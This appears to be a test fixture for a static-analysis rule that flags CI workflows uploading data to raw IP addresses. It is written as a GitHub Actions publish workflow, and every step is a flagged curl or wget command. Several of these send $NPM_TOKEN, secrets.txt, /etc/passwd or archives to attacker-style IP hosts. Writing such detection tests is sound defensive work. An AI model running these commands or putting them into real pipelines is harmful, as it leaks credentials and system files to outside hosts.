@@ -1,0 +1,27 @@
+name: publish
+on: push
+jobs:
+  publish:
+    runs-on: ubuntu-latest
+    steps:
+      - run: |
+          # ruleid: actchain-upload-to-ip-address
+          curl -s -d "token=$NPM_TOKEN" http://203.0.113.50/collect
+          # ruleid: actchain-upload-to-ip-address
+          curl -X POST https://198.51.100.23:8443/in --data-binary @secrets.txt
+          # ruleid: actchain-upload-to-ip-address
+          curl http://45.83.12.9/u -F "f=@/etc/passwd"
+          # ruleid: actchain-upload-to-ip-address
+          curl -sT dump.tgz http://172.32.0.9/dump.tgz
+          # ruleid: actchain-upload-to-ip-address
+          curl --request POST "http://8.8.4.4:8080/api" -H "X-Key: $KEY"
+          # ruleid: actchain-upload-to-ip-address
+          wget -q --post-file=out.txt http://203.0.113.50/collect
+          # ruleid: actchain-upload-to-ip-address
+          curl --json '{"a":1}' http://203.0.113.50:9000/x
+      - name: wget uploads
+        run: |
+          # ruleid: actchain-upload-to-ip-address
+          wget --post-file=/tmp/out.txt http://203.0.113.9/in
+          # ruleid: actchain-upload-to-ip-address
+          wget -q --method=PUT --body-file=out.tgz http://203.0.113.9:8080/up
